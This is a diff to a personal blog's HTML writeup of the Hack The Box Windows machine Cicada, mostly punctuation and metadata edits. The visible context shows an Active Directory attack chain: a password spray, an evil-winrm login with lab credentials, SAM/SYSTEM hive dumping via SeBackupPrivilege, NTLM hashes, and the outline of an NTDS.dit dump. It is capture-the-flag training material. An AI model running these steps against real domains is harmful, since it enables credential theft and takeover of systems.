@@ -3,30 +3,43 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>HTB Cicada — Hack The Box Writeup · Akshit</title>
-<meta name="description" content="HTB Cicada (OffSec Proving Grounds Play) — full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<title>HTB Cicada - Hack The Box Writeup · Akshit</title>
+<meta name="description" content="HTB Cicada (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
 <meta name="theme-color" content="#030508">
 <meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshit0203.github.io/writeups/htb-cicada.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshit0203.github.io/writeups/htb-cicada.html">
+<meta property="og:title" content="HTB Cicada - Hack The Box Writeup · Akshit">
+<meta property="og:description" content="HTB Cicada (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="HTB Cicada - Hack The Box Writeup · Akshit">
+<meta name="twitter:description" content="HTB Cicada (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
 <link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="../assets/css/style.css">
 <link rel="stylesheet" href="../assets/css/writeup.css">
 </head>
 <body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
 <div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
 <div class="bg-glow" aria-hidden="true"></div>
 <div class="noise" aria-hidden="true"></div>
 
 <header class="topbar scrolled">
   <div class="wrap">
-    <a class="brand" href="../index.html" aria-label="Akshit — home"><span class="logo">A</span>Akshit</a>
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
     <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
   </div>
 </header>
 
-<main class="wu-wrap">
+<main class="wu-wrap" id="main-content">
   <header class="wu-head">
-    <p class="eyebrow">Hack The Box · Windows</p>
+    <p class="eyebrow">Hack The Box · Windows · ~6 min read</p>
     <h1>HTB Cicada</h1>
     <div class="wu-meta"><span class="wu-pill">Windows</span><span class="wu-pill cat">Active Directory</span><span class="wu-pill diff">Easy</span><span class="wu-date">2024-08-26</span></div>
     <p class="wu-path">Guest SMB <span class="arr">→</span> RID brute + spray <span class="arr">→</span> creds in LDAP &amp; shares <span class="arr">→</span> SeBackupPrivilege <span class="arr">→</span> NTDS dump</p>
@@ -38,16 +51,16 @@
     <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
 <ul>
 <li><a href="#attack-path-overview">Attack Path Overview</a></li>
-<li><a href="#1-enumeration-nmap">1. Enumeration — Nmap</a></li>
+<li><a href="#1-enumeration-nmap">1. Enumeration - Nmap</a></li>
 <li><a href="#2-guest-smb-hr-notice">2. Guest SMB → HR Notice</a></li>
 <li><a href="#3-rid-brute-forcing">3. RID Brute Forcing</a></li>
 <li><a href="#4-password-spray-michaelwrightson">4. Password Spray → michael.wrightson</a></li>
 <li><a href="#5-ldap-description-davidorelious">5. LDAP Description → david.orelious</a></li>
 <li><a href="#6-dev-share-emilyoscars">6. DEV Share → emily.oscars</a></li>
-<li><a href="#7-foothold-winrm-as-emilyoscars">7. Foothold — WinRM as emily.oscars</a></li>
+<li><a href="#7-foothold-winrm-as-emilyoscars">7. Foothold - WinRM as emily.oscars</a></li>
 <li><a href="#8-sebackupprivilege-local-administrator-hash-sam-dump">8. SeBackupPrivilege → Local Administrator Hash (SAM Dump)</a></li>
 <li><a href="#9-pass-the-hash-administrator">9. Pass-the-Hash → Administrator</a></li>
-<li><a href="#10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump — NTDS.dit via Diskshadow</a></li>
+<li><a href="#10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump - NTDS.dit via Diskshadow</a></li>
 <li><a href="#credential-summary">Credential Summary</a></li>
 <li><a href="#sebackupprivilege-reference">SeBackupPrivilege Reference</a></li>
 <li><a href="#lessons-learned">Lessons Learned</a></li>
@@ -58,7 +71,7 @@
 <blockquote>
 <p><strong>Platform:</strong> Hack The Box
 <strong>OS:</strong> Windows Server 2022 (Active Directory)
-<strong>Domain:</strong> <code>cicada.htb</code> — DC <code>CICADA-DC</code> (<code>CICADA-DC.cicada.htb</code>)
+<strong>Domain:</strong> <code>cicada.htb</code> - DC <code>CICADA-DC</code> (<code>CICADA-DC.cicada.htb</code>)
 <strong>Difficulty:</strong> Easy</p>
 </blockquote>
 <h2 id="attack-path-overview">Attack Path Overview</h2>
@@ -72,7 +85,7 @@
 <li><strong>SeBackupPrivilege</strong> – <code>emily.oscars</code> is in <strong>Backup Operators</strong>; dump SAM/SYSTEM → local Administrator hash → Pass-the-Hash. Optionally dump NTDS.dit via diskshadow for all domain hashes.</li>
 </ol>
 <hr />
-<h2 id="1-enumeration-nmap">1. Enumeration — Nmap</h2>
+<h2 id="1-enumeration-nmap">1. Enumeration - Nmap</h2>
 <pre><code class="language-bash">sudo nmap --min-rate 10000 -sCV -p- -Pn 10.129.76.26
 
 </code></pre>
@@ -159,7 +172,7 @@ SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\david.orelious:Cicada$M6Corpb*
 SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\emily.oscars:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
 
 </code></pre>
-<p>Only <code>michael.wrightson</code> still uses the default password — everyone else has changed theirs.</p>
+<p>Only <code>michael.wrightson</code> still uses the default password - everyone else has changed theirs.</p>
 <pre><code>michael.wrightson : Cicada$M6Corpb*@Lp#nZp!8
 
 </code></pre>
@@ -207,7 +220,7 @@ Write-Host &quot;Backup completed successfully. Backup file saved to: $backupFil
 
 </code></pre>
 <hr />
-<h2 id="7-foothold-winrm-as-emilyoscars">7. Foothold — WinRM as <code>emily.oscars</code></h2>
+<h2 id="7-foothold-winrm-as-emilyoscars">7. Foothold - WinRM as <code>emily.oscars</code></h2>
 <pre><code class="language-bash">evil-winrm -i 10.129.76.26 -u 'emily.oscars' -p 'Q!3@Lp#M6b*7t*Vt'
 
 </code></pre>
@@ -230,7 +243,7 @@ SeBackupPrivilege             Back up files and directories  Enabled
 SeRestorePrivilege            Restore files and directories  Enabled
 
 </code></pre>
-<p><code>emily.oscars</code> is in <strong>Backup Operators</strong> with <strong>SeBackupPrivilege</strong> enabled — she can read any file on the system regardless of ACLs.</p>
+<p><code>emily.oscars</code> is in <strong>Backup Operators</strong> with <strong>SeBackupPrivilege</strong> enabled - she can read any file on the system regardless of ACLs.</p>
 <hr />
 <h2 id="8-sebackupprivilege-local-administrator-hash-sam-dump">8. SeBackupPrivilege → Local Administrator Hash (SAM Dump)</h2>
 <p>Extract the SAM and SYSTEM hives from the registry:</p>
@@ -278,7 +291,7 @@ DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c0
 
 </code></pre>
 <hr />
-<h2 id="10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump — NTDS.dit via Diskshadow</h2>
+<h2 id="10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump - NTDS.dit via Diskshadow</h2>
 <p>Since this is a DC, you can also dump all domain credentials using diskshadow to create a volume shadow copy of the <code>C:</code> drive:</p>
 <p>On Kali, create <code>viper.dsh</code>:</p>
 <pre><code class="language-bash">gedit viper.dsh
@@ -391,16 +404,16 @@ cicada.htb\emily.oscars:1601:aad3b435b51404eeaad3b435b51404ee:559048ab2d168a4edf
 </table>
 <h2 id="lessons-learned">Lessons Learned</h2>
 <ul>
-<li><strong>HR notices and default passwords</strong> are a real initial vector — always search SMB shares for readable documents before trying advanced attacks.</li>
+<li><strong>HR notices and default passwords</strong> are a real initial vector - always search SMB shares for readable documents before trying advanced attacks.</li>
 <li><strong>Credential chains</strong>: each user unlocks the next. <code>guest</code> → HR notice → spray → <code>michael.wrightson</code> → LDAP description → <code>david.orelious</code> → DEV share script → <code>emily.oscars</code>.</li>
-<li><strong>Never put passwords in LDAP description fields</strong> or backup scripts — both are easily enumerable.</li>
+<li><strong>Never put passwords in LDAP description fields</strong> or backup scripts - both are easily enumerable.</li>
 <li><strong>Backup Operators / SeBackupPrivilege</strong> = read any file. On a non-DC, dump SAM+SYSTEM for local admin. On a DC, also dump NTDS.dit via diskshadow for every domain account.</li>
 <li><strong>SAM dump vs NTDS dump</strong>: SAM gives local accounts only; NTDS.dit (requires diskshadow on a DC) gives all domain credentials.</li>
 </ul>
     </article>
   </div>
 
-  <footer class="wu-foot"><a class="btn" href="../index.html#writeups">← Back to all writeups</a></footer>
+  <footer class="wu-foot"><a class="wu-nav prev" href="htb-certified.html"><span>&larr; Previous</span><b>HTB Certified</b></a><a class="wu-nav all" href="../index.html#writeups">All writeups</a><a class="wu-nav next" href="ad-chain-crosslink.html"><span>Next &rarr;</span><b>Hacker Blueprint AD Chain: Crosslink</b></a></footer>
 </main>
 </body>
 </html>
